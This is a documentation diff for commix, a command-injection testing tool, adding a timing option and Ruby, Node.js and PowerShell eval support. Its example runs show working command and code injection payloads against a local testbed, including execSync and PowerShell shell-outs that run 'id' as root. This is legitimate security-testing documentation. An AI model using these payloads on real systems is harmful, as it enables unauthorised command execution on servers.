@@ -223,6 +223,8 @@ Options:
     --mine-endpoints    Mine for endpoints named in the scripts a page loads.
     --skip-calc         Skip the mathematic calculation during the detection
                         phase.
+    --skip-subst        Confirm the time-based technique with a plain,
+                        uncomputed delay, instead of command substitution.
     --skip-empty        Skip testing the parameter(s) with empty value(s).
     --skip-static       Skip testing the parameter(s) that do not appear to be
                         dynamic.
@@ -408,6 +410,7 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Mine for hidden parameters](#mine-for-hidden-parameters)
   - [Mine for endpoints named in the scripts a page loads](#mine-for-endpoints-named-in-the-scripts-a-page-loads)
   - [Skip the mathematic calculation during the detection phase](#skip-the-mathematic-calculation-during-the-detection-phase)
+  - [Confirm the time-based technique with a plain, uncomputed delay](#confirm-the-time-based-technique-with-a-plain-uncomputed-delay)
   - [Skip parameters with empty values during injection tests](#skip-parameters-with-empty-values-during-injection-tests)
   - [Skip parameters that do not appear to be dynamic](#skip-parameters-that-do-not-appear-to-be-dynamic)
   - [Compare pages by their textual content](#compare-pages-by-their-textual-content)
@@ -1031,21 +1034,21 @@ all four techniques:
 ```text
 Identified the following injection point with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
 ```
 
 ### Reload target URL (on each request)
@@ -1395,21 +1398,21 @@ more requests):
 ```text
 Identified the following injection point with a total of 162 HTTP(S) requests:
 Parameter: referer (HTTP Header)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: https://google.com';echo NNUYKP$((31+93))$(echo NNUYKP)NNUYKP;'
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: https://google.com';echo NNUYKP$((31+93))$(echo NNUYKP)NNUYKP;'
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: https://google.com'\nZYP="$(echo CKPGIW)"\n[ ${#ZYP} -eq 6 ]\n'
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: https://google.com'\nZYP="$(echo CKPGIW)"\n[ ${#ZYP} -eq 6 ]\n'
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: https://google.com';ZYP=$(echo EYRSHP);ZYP1=${#ZYP};sleep $((5*(6==$ZYP1)));'
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: https://google.com';ZYP=$(echo EYRSHP);ZYP1=${#ZYP};sleep $((5*(6==$ZYP1)));'
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: https://google.com';echo FAYCXX >/var/www/commix-testbed.com/public_html/FAYCXX.txt;'
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: https://google.com';echo FAYCXX >/var/www/commix-testbed.com/public_html/FAYCXX.txt;'
 ```
 
 ### `User-Agent` HTTP header
@@ -1438,21 +1441,21 @@ the run scoped to just this header):
 ```text
 Identified the following injection point with a total of 162 HTTP(S) requests:
 Parameter: user-agent (HTTP Header)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: Mozilla/5.0';echo ZBUNJZ$((19+83))$(echo ZBUNJZ)ZBUNJZ;'
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: Mozilla/5.0';echo ZBUNJZ$((19+83))$(echo ZBUNJZ)ZBUNJZ;'
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: Mozilla/5.0'\nLVZ="$(echo GTSAAF)"\n[ ${#LVZ} -eq 6 ]\n'
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: Mozilla/5.0'\nLVZ="$(echo GTSAAF)"\n[ ${#LVZ} -eq 6 ]\n'
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: Mozilla/5.0';LVZ=$(echo VVZFBG);LVZ1=${#LVZ};sleep $((5*(6==$LVZ1)));'
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: Mozilla/5.0';LVZ=$(echo VVZFBG);LVZ1=${#LVZ};sleep $((5*(6==$LVZ1)));'
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: Mozilla/5.0';echo BFDUHA >/var/www/commix-testbed.com/public_html/BFDUHA.txt;'
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: Mozilla/5.0';echo BFDUHA >/var/www/commix-testbed.com/public_html/BFDUHA.txt;'
 ```
 
 ### Use random `User-Agent` HTTP header
@@ -1537,17 +1540,17 @@ this host's timing measurements too noisy to settle on a verdict:
 ```text
 Identified the following injection point with a total of 16 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: MTI3LjAuMC4xO2VjaG8gVFlTRFBDJCgoMTUrNzQpKSQoZWNobyBUWVNEUEMpVFlTRFBDOw==
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: MTI3LjAuMC4xO2VjaG8gVFlTRFBDJCgoMTUrNzQpKSQoZWNobyBUWVNEUEMpVFlTRFBDOw==
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: MTI3LjAuMC4xO1NaRz0iJChlY2hvIExFTk1JRSkiO1sgJHsjU1pHfSAtZXEgNiBdOw==
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: MTI3LjAuMC4xO1NaRz0iJChlY2hvIExFTk1JRSkiO1sgJHsjU1pHfSAtZXEgNiBdOw==
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: MTI3LjAuMC4xO2VjaG8gV0NNV1BDID4vdmFyL3d3dy9jb21taXgtdGVzdGJlZC5jb20vcHVibGljX2h0bWwvV0NNV1BDLnR4dDs=
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: MTI3LjAuMC4xO2VjaG8gV0NNV1BDID4vdmFyL3d3dy9jb21taXgtdGVzdGJlZC5jb20vcHVibGljX2h0bWwvV0NNV1BDLnR4dDs=
 ```
 
 ```bash
@@ -1561,17 +1564,17 @@ the Base64 example above:
 ```text
 Identified the following injection point with a total of 27 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: 3132372e302e302e313b6563686f204f414e51574924282833392b3134292924286563686f204f414e515749294f414e5157493b
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: 3132372e302e302e313b6563686f204f414e51574924282833392b3134292924286563686f204f414e515749294f414e5157493b
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: 3132372e302e302e313b4d574b3d2224286563686f204e575448535629223b6966205b20247b234d574b7d202d65712036205d3b7468656e206563686f204c455859554b3b66693b
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: 3132372e302e302e313b4d574b3d2224286563686f204e575448535629223b6966205b20247b234d574b7d202d65712036205d3b7468656e206563686f204c455859554b3b66693b
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: 3132372e302e302e313b6563686f20484558414658203e2f7661722f7777772f636f6d6d69782d746573746265642e636f6d2f7075626c69635f68746d6c2f4845584146582e7478743b
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: 3132372e302e302e313b6563686f20484558414658203e2f7661722f7777772f636f6d6d69782d746573746265642e636f6d2f7075626c69635f68746d6c2f4845584146582e7478743b
 ```
 
 ### Set custom `Cookie` header values
@@ -1592,21 +1595,21 @@ confirmed injectable via all four techniques:
 ```text
 Identified the following injection point with a total of 58 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: 127.0.0.1;echo DDKZJD$((7+44))$(echo DDKZJD)DDKZJD;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: 127.0.0.1;echo DDKZJD$((7+44))$(echo DDKZJD)DDKZJD;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: 127.0.0.1&&RNV="$(echo WKNWNY)"&&[ ${#RNV} -eq 6 ]&&:
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1&&RNV="$(echo WKNWNY)"&&[ ${#RNV} -eq 6 ]&&:
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: 127.0.0.1&sleep 0 &&RNV=$(echo LXTHYW)&&RNV1=${#RNV}&&[ 6 -eq $RNV1 ]&&sleep 5&&:
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1&sleep 0 &&RNV=$(echo LXTHYW)&&RNV1=${#RNV}&&[ 6 -eq $RNV1 ]&&sleep 5&&:
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
 ```
 
 ### Load cookies from a file
@@ -1713,9 +1716,24 @@ python commix.py --url="http://commix-testbed/scenarios/custom-header/xff(classi
 the custom header, and it comes back confirmed injectable:
 
 ```text
-[08:33:55] [info] Setting (custom) X-Forwarded-For HTTP Header for tests.
-[08:33:56] [info] (custom) X-Forwarded-For HTTP Header appears to be injectable via results-based classic command injection technique.
-  * Payload: 127.0.0.1;echo JYAAIN$((61+73))$(echo JYAAIN)JYAAIN;
+(custom) X-Forwarded-For HTTP Header is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Identified the following injection point(s) with a total of 248 HTTP(S) requests:
+Parameter: x-forwarded-for (HTTP Header)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: 127.0.0.1;echo DVNIUO$((13+68))$(echo DVNIUO)DVNIUO;
+
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1\nIFQ="$(echo WTZVDK)"\n[ ${#IFQ} -eq 6 ]\n
+
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1;IFQ=$(echo XFPOMS);IFQ1=${#IFQ};sleep $((5*(6==$IFQ1)));
+
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: 127.0.0.1;IFQ=$(echo CPXAZP >/tmp/ATPPBS.txt);IFQ=$(cat /tmp/ATPPBS.txt);IFQ1=${#IFQ};sleep $((5*(6==${IFQ1})));
 ```
 
 ### Set extra HTTP headers (bulk)
@@ -2115,9 +2133,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Identified the following injection point with a total of 8 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: SYM;echo TYOSXV$((91+75))$(echo TYOSXV)TYOSXV;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: SYM;echo TYOSXV$((91+75))$(echo TYOSXV)TYOSXV;
 ```
 
 ### Set how often the safe URL is visited
@@ -2646,9 +2664,9 @@ python commix.py --url="http://www.target.com/cgi-bin/status/" --module=shellsho
 [info] Cookie HTTP Header appears to be injectable via shellshock module results-based command injection technique.
 Identified the following injection point with a total of 2 HTTP(S) requests:
 Parameter: Cookie (HTTP Header)
-  * Technique: Shellshock module
-  * Type: Results-based command injection
-  * Payload: () { :; }; echo CVE-2014-6271:Done;
+ * Technique: Shellshock module
+ * Type: Results-based command injection
+ * Payload: () { :; }; echo CVE-2014-6271:Done;
 ```
 
 Proving execution out-of-band, where the CGI response carries nothing back:
@@ -2834,9 +2852,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic_quot
 ```text
 Identified the following injection point with a total of 42 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: YSR';echo IYJJIX$((15+16))$(echo IYJJIX)IYJJIX;'
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: YSR';echo IYJJIX$((15+16))$(echo IYJJIX)IYJJIX;'
 ```
 
 ### Prepend custom string (to all injection payloads)
@@ -2863,9 +2881,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic_quot
 ```text
 Identified the following injection point with a total of 48 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: QWH'\necho CMUYUJ$((27+21))$(echo CMUYUJ)CMUYUJ\n
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: QWH'\necho CMUYUJ$((27+21))$(echo CMUYUJ)CMUYUJ\n
 ```
 
 ### Use tamper scripts to modify payloads
@@ -2952,7 +2970,7 @@ Option: `--eval[=LANG]`
 
 commix tests for command injection by default. This switch points the same techniques at code the application evaluates at runtime instead, through `eval()` or a function like it (e.g. `assert()`, or `preg_replace()` with the `/e` modifier in `PHP`). What is injected changes; how execution is proven does not, so this combines with [`--technique`](https://github.com/commixproject/commix/wiki/Usage#select-techniques-to-use-during-testing).
 
-Given on its own it covers every language that is supported - currently `php` and `python`. Naming one (e.g. `--eval="php"`) limits it to that language; short names are accepted, so `--eval="py"` and `--eval="python"` are the same, as they are for [`--interpreter`](https://github.com/commixproject/commix/wiki/Usage#use-an-alternative-interpreter-for-payloads).
+Given on its own it covers every language that is supported - currently `php`, `python`, `ruby`, `javascript` and `powershell`. Naming one (e.g. `--eval="php"`) limits it to that language; short names are accepted, so `--eval="py"` and `--eval="python"` are the same, as they are for [`--interpreter`](https://github.com/commixproject/commix/wiki/Usage#use-an-alternative-interpreter-for-payloads) - `--eval="rb"`/`--eval="ruby"`, `--eval="js"`/`--eval="javascript"` and `--eval="ps"`/`--eval="powershell"` likewise.
 
 > [!NOTE]
 > - Every technique reaches the code injection sink, so `--eval` on its own tests all of them - results-based and blind code injection - and the out-of-band technique carries whichever sink it is given.
@@ -2971,6 +2989,79 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/eval.php?use
 [info] GET parameter 'user' appears to be injectable via time-based blind code injection technique.
 ```
 
+`ruby` reaches the same shape of sink through Ruby's own `eval`:
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/ruby/eval.rb" --data="user=test" --eval=ruby --technique=r --os-cmd="id"
+```
+
+**PoC (verified against `http://localhost:8083`):**
+```text
+Identified the following injection point with a total of 15 HTTP(S) requests:
+Parameter: user (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: test'+`echo PKRZML`+`echo $((66+44))`+`echo PKRZML`+`echo PKRZML`+'
+Web application technology: 'Apache 2.4.7, RB'
+Command shell: 'POSIX'
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+```
+
+`javascript` reaches the same shape of sink through Node's own `eval`. This one scenario is served
+by its own Node process on a different port from the rest of the testbed, not by its Apache - the
+base image's glibc predates any Node build that would still run there:
+
+```bash
+python commix.py --url="http://localhost:8087/" --data="user=test" --eval=javascript --technique=r --os-cmd="id"
+```
+
+**PoC (verified against `http://localhost:8087`):**
+```text
+Identified the following injection point with a total of 15 HTTP(S) requests:
+Parameter: user (POST)
+ * Technique: Results-based
+ * Type: Classic code injection
+ * Payload: test'+require("child_process").execSync("echo UECZOO").toString()+require("child_process").execSync("echo $((97+84))").toString()+require("child_process").execSync("echo UECZOO").toString()+require("child_process").execSync("echo UECZOO").toString()+'
+Command shell: 'POSIX'
+[info] Executing operating system command: 'id'.
+Execution output: 'uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)'
+```
+
+`powershell` reaches a PowerShell `Invoke-Expression` sink the same way. It is the one language here
+where `Invoke-Expression` is not how the grammar itself runs a command: that cmdlet reads a string as
+PowerShell's own syntax, not as a pass-through to whatever shell the target's default one is, so a
+command built for that shell (`cmd.exe`'s `for /f` loops, or a POSIX one's `$(...)`) is shelled out to
+directly instead (`cmd /c` on Windows, `/bin/sh -c` elsewhere). It is also the one language whose
+comparison operators are worded (`-eq`, `-ne`, ...) rather than symbolic (`==`, `!=`, ...), which the
+boolean-based, time-based and tempfile-based techniques now ask each grammar for by name rather than
+assuming:
+
+```bash
+python commix.py --url="http://TARGET/eval.ps1" --data="name=test" --eval=powershell --os-cmd="id"
+```
+
+**Verified directly against a live `Invoke-Expression` sink** (a stable multi-request PowerShell
+HTTP target was not available in the environment this was built in, so the payloads below were
+confirmed by feeding commix's own generated strings straight into PowerShell 7, rather than captured
+from a full CLI run):
+
+```text
+Boolean-based, condition true:  test'+$(if (((((/bin/sh -c 'echo TAG' 2>&1) | Out-String)).TrimEnd()).Length -eq 6) { '' } else { throw 'x' })+'
+  -> Hello, test!
+Boolean-based, condition false: test'+$(if (((((/bin/sh -c 'echo TAG' 2>&1) | Out-String)).TrimEnd()).Length -eq 7) { '' } else { throw 'x' })+'
+  -> Exception: x
+Results-based, cmd_execution:   test'+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+((/bin/sh -c 'id' 2>&1) | Out-String)+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+((/bin/sh -c 'echo TAG' 2>&1) | Out-String)+'
+  -> Hello, TAG TAG uid=0(root) gid=0(root) groups=0(root) TAG TAG!
+```
+
+> [!NOTE]
+> - `('+'` / `'+'`) is the boundary this closes a single-quoted context with - the same `'` prefix
+>   and suffix `--level=3` already brute-forces for every other language.
+> - Time-based delays through `Start-Sleep`, and stops the page (rather than exiting the whole
+>   process) by throwing where the condition does not hold - a long-running PowerShell host keeps
+>   serving the next request either way, unlike one asked to exit outright.
+
 ### Skip specified injection technique(s)
 Option: `--skip-technique=TECH`
 
@@ -2987,13 +3078,13 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Identified the following injection point with a total of 18 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: BLK;echo UYSJFQ$((49+83))$(echo UYSJFQ)UYSJFQ;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: BLK;echo UYSJFQ$((49+83))$(echo UYSJFQ)UYSJFQ;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: BLK;KKJ="$(echo QHLEVK)";if [ ${#KKJ} -eq 6 ];then echo KHOBAM;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: BLK;KKJ="$(echo QHLEVK)";if [ ${#KKJ} -eq 6 ];then echo KHOBAM;fi;
 ```
 
 ### Select or skip the boundaries a technique is tried with
@@ -3028,17 +3119,17 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Identified the following injection point with a total of 7 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: DDS;echo DJTSZR$((45+10))$(echo DJTSZR)DJTSZR;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: DDS;echo DJTSZR$((45+10))$(echo DJTSZR)DJTSZR;
 ```
 `--test-skip="%0a"` still finds it, since the semicolon boundary it fell back on was never excluded:
 ```text
 Identified the following injection point with a total of 7 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: ZSM;echo TDXGFO$((2+14))$(echo TDXGFO)TDXGFO;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: ZSM;echo TDXGFO$((2+14))$(echo TDXGFO)TDXGFO;
 ```
 
 To narrow both at once, use each option for what it is for:
@@ -3051,9 +3142,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Identified the following injection point with a total of 44 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: VPW|[ 6 -ne $(printf '%s' "EZXFUZ" | wc -c) ]||sleep 5|:
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: VPW|[ 6 -ne $(printf '%s' "EZXFUZ" | wc -c) ]||sleep 5|:
 ```
 
 **When this is worth reaching for.** Where the shape of a request is constrained by something other than the target: a proxy in front of the application that rejects a newline, a value that ends up somewhere a semicolon cannot travel, or a boundary already known to work that is worth going straight back to. It also cuts the number of requests a run spends, which matters against a target being tested gently.
@@ -3081,9 +3172,9 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Identified the following injection point with a total of 45 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: LFP;VHT=$(echo VQUXEX);VHT1=${#VHT};sleep $((5*(6==$VHT1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: LFP;VHT=$(echo VQUXEX);VHT1=${#VHT};sleep $((5*(6==$VHT1)));
 ```
 
 
@@ -3113,21 +3204,21 @@ the value baked straight into the sleep condition of the time-based and file-bas
 ```text
 Identified the following injection point with a total of 82 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: DDY;echo FTJZFP$((4+92))$(echo FTJZFP)FTJZFP;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: DDY;echo FTJZFP$((4+92))$(echo FTJZFP)FTJZFP;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: DDY;WIT="$(echo CKRNYL)";if [ ${#WIT} -eq 6 ];then echo ALHQOD;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: DDY;WIT="$(echo CKRNYL)";if [ ${#WIT} -eq 6 ];then echo ALHQOD;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: DDY&WIT=$(echo CDVWHF)&&[ 6 -eq ${#WIT} ]&&sleep 5.0&
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: DDY&WIT=$(echo CDVWHF)&&[ 6 -eq ${#WIT} ]&&sleep 5.0&
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: DDY&WIT=$(echo MXCWHM >/tmp/ONEKWE.txt)&&WIT=$(cat /tmp/ONEKWE.txt)&&WIT1=${#WIT}&&[ 6 -eq ${WIT1} ]&&sleep 5.0&
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: DDY&WIT=$(echo MXCWHM >/tmp/ONEKWE.txt)&&WIT=$(cat /tmp/ONEKWE.txt)&&WIT1=${#WIT}&&[ 6 -eq ${WIT1} ]&&sleep 5.0&
 ```
 
 ### Set web server temporary directory path for file uploads
@@ -3145,21 +3236,21 @@ for one:
 ```text
 Identified the following injection point with a total of 78 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: CTN;echo KMMTBZ$((95+74))$(echo KMMTBZ)KMMTBZ;
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: CTN;echo KMMTBZ$((95+74))$(echo KMMTBZ)KMMTBZ;
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: CTN;IXF="$(echo ADMAKC)";if [ ${#IXF} -eq 6 ];then echo BJTXSH;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: CTN;IXF="$(echo ADMAKC)";if [ ${#IXF} -eq 6 ];then echo BJTXSH;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: CTN;IXF=$(echo YZECZI);IXF1=${#IXF};sleep $((5*(6==$IXF1)));
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: CTN;IXF=$(echo YZECZI);IXF1=${#IXF};sleep $((5*(6==$IXF1)));
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: CTN;IXF=$(echo UIRZCH >/tmp/WDEHSF.txt);IXF1=$(cat /tmp/WDEHSF.txt);if [ 6 -eq ${#IXF1} ];then echo BJTXSH;fi;
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: CTN;IXF=$(echo UIRZCH >/tmp/WDEHSF.txt);IXF1=$(cat /tmp/WDEHSF.txt);if [ 6 -eq ${#IXF1} ];then echo BJTXSH;fi;
 [info] Cleaning up the file ('/tmp/WDEHSF.txt') used for command execution.
 ```
 
@@ -3209,21 +3300,23 @@ python commix.py --url="http://commix-testbed/scenarios/stateful/interpreter.php
 ```text
 Identified the following injection point with a total of 98 HTTP(S) requests:
 Parameter: addr (GET)
-  * Technique: Results-based
-  * Type: Classic command injection
-  * Payload: EOV;python3 -c "print('TAXDQT'+str(int(2+99))+'TAXDQT'+'TAXDQT')";
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: EOV;python3 -c "print('TAXDQT'+str(int(2+99))+'TAXDQT'+'TAXDQT')";
 
-  * Technique: Boolean-based
-  * Type: Blind command injection
-  * Payload: EOV;QLV="$(echo AIHMRX)";if [ ${#QLV} -eq 6 ];then echo UTBJBF;fi;
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: EOV;QLV="$(echo AIHMRX)";if [ ${#QLV} -eq 6 ];then echo UTBJBF;fi;
 
-  * Technique: Time-based
-  * Type: Blind command injection
-  * Payload: EOV;QLV1=$(python3 -c "print(len('GUZXVX'))");$(python3 -c "import timetime.sleep($((5*(6==${QLV1}))))");
+ * Technique: Time-based
+ * Type: Blind command injection
+ * Payload: EOV;QLV1=$(python3 -c "print(len('GUZXVX'))");$(python3 -c "import time
+time.sleep($((5*(6==${QLV1}))))");
 
-  * Technique: File-based
-  * Type: Blind command injection
-  * Payload: EOV;$(python3 -c "f = open('/tmp/PAWNKK.txt', 'w')\nf.write('JSWIWA')\nf.close()\n");QLV1=$(python3 -c "with open('/tmp/PAWNKK.txt') as file: print(len(file.readline()))");$(python3 -c "import timetime.sleep($((5*(6==${QLV1}))))");
+ * Technique: File-based
+ * Type: Blind command injection
+ * Payload: EOV;$(python3 -c "f = open('/tmp/PAWNKK.txt', 'w')\nf.write('JSWIWA')\nf.close()\n");QLV1=$(python3 -c "with open('/tmp/PAWNKK.txt') as file: print(len(file.readline()))");$(python3 -c "import time
+time.sleep($((5*(6==${QLV1}))))");
 ```
 
 ### Execute a single OS command on the target and show output
@@ -3306,49 +3399,49 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 **PoC (verified against `http://localhost:8081`):** with all four techniques detected on the same parameter, `--proof` re-verifies each one separately and prints (and saves to `proof.txt`) an entry per technique:
 ```text
 Proved exploitation of the following injection point(s):
-  * Target: http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1
-  * Back-end: Unix-like
-  * Verified: 2026-09-28 14:15:54
-  * Parameter: addr (GET)
-  * Technique: Results-based
-  * Challenge: The target must work out 3012516 + 6616933 = 9629449, drawn at random after the scan started.
+ * Target: http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1
+ * Back-end: Unix-like
+ * Verified: 2026-09-28 14:15:54
+ * Parameter: addr (GET)
+ * Technique: Results-based
+ * Challenge: The target must work out 3012516 + 6616933 = 9629449, drawn at random after the scan started.
                (the product is in no page, cache or reflection - only something that executes could return it.)
                sent: echo XZNABL$((3012516+6616933))XZNABL
                answered: XZNABL9629449XZNABL
                spent: 1 request, 0.02s
-  * Control: The unmodified page does not contain the answer. (CONFIRMED)
+ * Control: The unmodified page does not contain the answer. (CONFIRMED)
              unmodified request: 0.017s on average over 30 samples.
-  * Verdict: The target executed what was sent and returned the result. (PROVEN)
-  * Parameter: addr (GET)
-  * Technique: Boolean-based
-  * Challenge: The target must work out 9366005 + 7976775 = 17342780, drawn at random after the scan started.
+ * Verdict: The target executed what was sent and returned the result. (PROVEN)
+ * Parameter: addr (GET)
+ * Technique: Boolean-based
+ * Challenge: The target must work out 9366005 + 7976775 = 17342780, drawn at random after the scan started.
                (the product is in no page, cache or reflection - only something that executes could return it.)
                sent: echo OCHMYV$((9366005+7976775))OCHMYV
                answered: OCHMYV17342780OCHMYV
                spent: 150 requests, 4.21s
-  * Control: The unmodified page does not contain the answer. (CONFIRMED)
+ * Control: The unmodified page does not contain the answer. (CONFIRMED)
              unmodified request: 0.017s on average over 30 samples.
-  * Verdict: The target executed what was sent and returned the result. (PROVEN)
-  * Parameter: addr (GET)
-  * Technique: Time-based
-  * Challenge: The target must work out 6111672 + 6585678 and answer whether it is 12697350, drawn at random after the scan started.
+ * Verdict: The target executed what was sent and returned the result. (PROVEN)
+ * Parameter: addr (GET)
+ * Technique: Time-based
+ * Challenge: The target must work out 6111672 + 6585678 and answer whether it is 12697350, drawn at random after the scan started.
                (the delay is the answer: held back where the product matches, returned at once where it does not.)
                matches: 5.04s
                does not: 0.06s
                (one request each, timed the way every other request in the run is.)
                spent: 2 requests, 5.10s
-  * Control: unmodified request: 0.017s on average over 30 samples.
-  * Verdict: The target worked out the value and answered it through the delay. (PROVEN)
-  * Parameter: addr (GET)
